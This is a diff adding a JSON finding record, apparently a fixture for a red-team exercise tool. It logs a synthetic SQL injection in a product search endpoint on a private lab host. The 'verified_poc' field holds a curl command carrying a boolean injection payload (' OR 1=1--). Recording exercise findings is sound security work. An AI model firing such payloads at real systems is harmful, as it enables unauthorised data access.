@@ -1,0 +1,26 @@
+{
+  "finding_id": "find-1a2b3c4d",
+  "exercise_run_id": "run-0001",
+  "target_asset": "WEB-01",
+  "title": "Synthetic: SQL injection in the product search",
+  "provenance": "verified",
+  "cwe_id": "CWE-89",
+  "stride_category": "Information Disclosure",
+  "mitre_technique_id": "T1190",
+  "exploit_status": "verified",
+  "verification_state": "verified",
+  "confirmation": "exploit",
+  "verified_poc": "curl -s -H 'X-Exercise-Run-ID: run-0001' 'http://172.16.10.10/rest/products/search?q=apple%27%20OR%201=1--'",
+  "created_at": "2026-01-01T00:00:05Z",
+  "chain": [
+    {
+      "order": 1,
+      "target": "172.16.10.10:80",
+      "technique": "T1190",
+      "description": "Synthetic step: boolean SQL injection in q",
+      "evidence": "synthetic-red-step-1",
+      "t_start": "2026-01-01T00:00:00Z",
+      "t_end": "2026-01-01T00:00:02Z"
+    }
+  ]
+}
